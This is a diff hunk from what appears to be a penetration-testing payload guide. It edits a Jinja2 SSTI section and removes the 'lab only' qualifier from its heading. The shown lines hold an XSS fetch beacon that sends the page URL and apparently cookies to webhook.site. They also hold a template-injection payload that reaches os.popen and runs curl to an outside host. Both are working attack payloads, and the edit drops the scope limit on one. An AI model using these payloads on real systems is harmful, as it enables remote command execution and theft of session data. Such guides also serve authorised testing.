@@ -156,7 +156,7 @@ fetch('https://webhook.site/<UUID>/x?l='+encodeURIComponent(location.href)+'&c='
 
 For DOM/screenshot evidence prefer XSS Hunter; webhook.site captures the fetch beacon and headers cleanly enough for confirmation.
 
-### 4.6 SSTI sanity (Jinja2 example — lab only)
+### 4.6 SSTI sanity (Jinja2 example)
 
 ```text
 {{ ''.__class__.__mro__[1].__subclasses__()[133].__init__.__globals__['__builtins__']['__import__']('os').popen('curl -s https://webhook.site/<UUID>?ok').read() }}
